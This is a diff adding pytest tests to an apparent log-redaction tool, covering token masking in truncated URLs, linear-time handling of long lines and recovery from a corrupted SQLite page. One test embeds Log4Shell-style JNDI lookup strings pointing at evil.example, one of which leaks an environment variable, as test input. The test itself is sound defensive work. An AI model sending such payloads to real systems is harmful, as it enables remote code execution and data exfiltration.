@@ -207,6 +207,13 @@ def test_a_password_in_an_address_that_older_agents_cut(headers):
     assert "://***" in line_for_storage(line(headers))
 
 
+def test_the_agent_counts_bytes():
+    value = f"/ä€?repo=https://oauth2:{JWT}".encode()[:200].decode()
+    query = (f"ä€={'x' * 1450}&repo=https://oauth2:{JWT}").encode()[:1536].decode()
+    text = line(f"[a: {value}; b: c]", query, httpUriPath=f"/a;{query}"[:1530])
+    assert "eyJ" not in line_for_storage(text)
+
+
 def test_a_password_in_a_query_that_older_agents_cut():
     query = ("pad=" + "x" * 1450 + f"&repo=https://oauth2:{JWT}")[:1536]
     assert "eyJ" not in line_for_storage(line(query=query, httpUriPath=f"/a;b?{query}"[:1536]))
@@ -225,6 +232,12 @@ def test_addresses_with_a_port_stay():
     assert line_for_storage(text) == text
 
 
+def test_the_host_of_an_attack_stays():
+    for attack in ("${jndi:ldap://${env:USER}.evil.example:1389}", "${jndi:ldap://evil.example:1389}"):
+        text = line(f"[a: {attack}{'A' * 200}]", attack + "A" * 1500)
+        assert line_for_storage(text) == text
+
+
 @pytest.mark.parametrize(
     "end", ["&url=http://a.b:8080&foo=bar", "&url=http://a.b&ref=foo:bar", "&url=https://***@a.b:8080&foo=bar:x"]
 )
@@ -236,7 +249,8 @@ def test_what_follows_an_address_in_a_long_query_stays(end):
 
 
 @pytest.mark.parametrize(
-    "piece", ["://", "://a:", "://a:b", "://a:1", "://a:}", "a:", "&", ";", "?", "%", "[", "; a: "]
+    "piece",
+    ["://", "://:", "://@", "://a:b@", "://a:", "://a:b", "://a:1", "://a:}", "a:", "&", ";", "?", "%", "[", "; a: "],
 )
 def test_long_lines_take_linear_time(piece):
     text = piece * (300_000 // len(piece))
@@ -462,6 +476,25 @@ def test_a_full_disk_does_not_keep_the_ui_from_starting(tmp_path, monkeypatch, c
     Store(path).close()
     assert SECRET not in everything(path)
     assert not wal_has_secret(tmp_path)
+
+
+def test_a_damaged_page_does_not_keep_the_ui_from_starting(tmp_path, caplog):
+    path = tmp_path / "t.db"
+    store = Store(str(path))
+    with an_earlier_version(store):
+        for i in range(300):
+            insert_event(store, "t", f"h{i}", ev(raw=line("[host: x]", "a" * 3000)))
+    store._fill_override()  # reads new rows at every start, also before
+    page = store._q("PRAGMA page_size", [])[0][0]
+    leaf = store._q("SELECT pageno FROM dbstat WHERE name = 'events' AND pagetype = 'leaf' ORDER BY pageno", [])[20][0]
+    store.close()
+    with path.open("r+b") as file:
+        file.seek((leaf - 1) * page)
+        file.write(bytes(page))
+    store = Store(str(path))
+    assert "malformed" in caplog.text
+    insert_event(store, "t", "later", ev())
+    store.close()
 
 
 def test_hidden_groups_stay_hidden(tmp_path):
